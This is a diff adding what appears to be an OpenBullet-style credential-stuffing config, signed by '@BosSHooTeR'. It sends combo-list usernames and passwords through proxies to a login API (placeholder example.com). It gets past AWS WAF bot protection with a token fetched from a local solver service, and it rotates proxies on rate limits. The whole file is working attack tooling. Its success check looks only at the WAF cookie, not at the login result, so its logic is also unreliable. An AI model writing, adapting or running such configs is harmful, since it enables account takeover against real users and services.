@@ -1,0 +1,173 @@
+data.UseProxy = true;
+
+BLOCK:ConstantString
+  value = "https://example.com"
+  => VAR @SITE
+ENDBLOCK
+
+BLOCK:ConstantString
+  value = "/api/login"
+  => VAR @LOGIN_PATH
+ENDBLOCK
+
+BLOCK:ConstantString
+  value = "windows-chrome"
+  => VAR @PROFILE
+ENDBLOCK
+
+BLOCK:ConstantString
+  value = @input.USER
+  => VAR @EMAIL
+ENDBLOCK
+
+BLOCK:ConstantString
+  value = @input.PASS
+  => VAR @PASS
+ENDBLOCK
+
+BLOCK:Keycheck
+  banIfNoMatch = False
+  KEYCHAIN FAIL OR
+    STRINGKEY @EMAIL EqualTo ""
+    STRINGKEY @PASS EqualTo ""
+ENDBLOCK
+
+BLOCK:Script
+INTERPRETER:NodeJS
+INPUT SITE,PROFILE
+BEGIN SCRIPT
+let tokenBody = JSON.stringify({ url: String(SITE), profile: String(PROFILE) });
+END SCRIPT
+OUTPUT String @tokenBody
+ENDBLOCK
+
+BLOCK:HttpRequest
+  url = "http://127.0.0.1:8090/token"
+  method = POST
+  httpLibrary = SystemNet
+  timeoutMilliseconds = 60000
+  customHeaders = ${("Accept", "application/json"), ("Content-Type", "application/json")}
+  TYPE:STANDARD
+  $"<tokenBody>"
+  "application/json"
+ENDBLOCK
+
+BLOCK:ConstantString
+  value = @data.RESPONSECODE
+  => VAR @tokenCode
+ENDBLOCK
+
+BLOCK:ConstantString
+  value = @data.SOURCE
+  => VAR @tokenRaw
+ENDBLOCK
+
+BLOCK:Keycheck
+  banIfNoMatch = False
+  KEYCHAIN FAIL OR
+    STRINGKEY @tokenCode NotEqualTo "200"
+ENDBLOCK
+
+BLOCK:Parse
+  input = @tokenRaw
+  jToken = "cookie"
+  MODE:Json
+  SAFE
+  => VAR @wafCookie
+ENDBLOCK
+
+BLOCK:Keycheck
+  banIfNoMatch = False
+  KEYCHAIN FAIL OR
+    STRINGKEY @wafCookie EqualTo ""
+ENDBLOCK
+
+BLOCK:Script
+INTERPRETER:NodeJS
+INPUT EMAIL,PASS
+BEGIN SCRIPT
+let loginBody = JSON.stringify({ email: String(EMAIL), password: String(PASS) });
+END SCRIPT
+OUTPUT String @loginBody
+ENDBLOCK
+
+BLOCK:HttpRequest
+  url = $"<SITE><LOGIN_PATH>"
+  method = POST
+  httpLibrary = SystemNet
+  timeoutMilliseconds = 30000
+  customHeaders = ${("Accept", "application/json"), ("Content-Type", "application/json"), ("Cookie", @wafCookie)}
+  TYPE:STANDARD
+  $"<loginBody>"
+  "application/json"
+ENDBLOCK
+
+BLOCK:ConstantString
+  value = @data.RESPONSECODE
+  => VAR @loginCode
+ENDBLOCK
+
+BLOCK:ConstantString
+  value = @data.SOURCE
+  => VAR @loginRaw
+ENDBLOCK
+
+BLOCK:Keycheck
+  banIfNoMatch = False
+  KEYCHAIN BAN OR
+    STRINGKEY @loginCode Contains "429"
+  KEYCHAIN FAIL OR
+    STRINGKEY @loginCode Contains "401"
+    STRINGKEY @loginCode Contains "403"
+    STRINGKEY @loginCode Contains "404"
+ENDBLOCK
+
+BLOCK:Script
+INTERPRETER:NodeJS
+INPUT wafCookie
+BEGIN SCRIPT
+let ck = String(wafCookie || "");
+let cookieState = "NO";
+if (ck.indexOf("aws-waf-token=") === 0) cookieState = "YES";
+else if (ck.length > 0) cookieState = "PARTIAL";
+let cookieLen = String(ck.length);
+END SCRIPT
+OUTPUT String @cookieState
+OUTPUT String @cookieLen
+ENDBLOCK
+
+BLOCK:ConstantString
+  value = "TRUE"
+  => CAP @LOGIN
+ENDBLOCK
+
+BLOCK:ConstantString
+  value = @loginCode
+  => CAP @STATUS
+ENDBLOCK
+
+BLOCK:ConstantString
+  value = @cookieState
+  => CAP @WAF_COOKIE
+ENDBLOCK
+
+BLOCK:ConstantString
+  value = @cookieLen
+  => CAP @WAF_COOKIE_LEN
+ENDBLOCK
+
+BLOCK:ConstantString
+  value = @SITE
+  => CAP @SITE
+ENDBLOCK
+
+BLOCK:ConstantString
+  value = "@BosSHooTeR"
+  => CAP @MADE_BY
+ENDBLOCK
+
+BLOCK:Keycheck
+  banIfNoMatch = False
+  KEYCHAIN SUCCESS OR
+    STRINGKEY @cookieState EqualTo "YES"
+ENDBLOCK
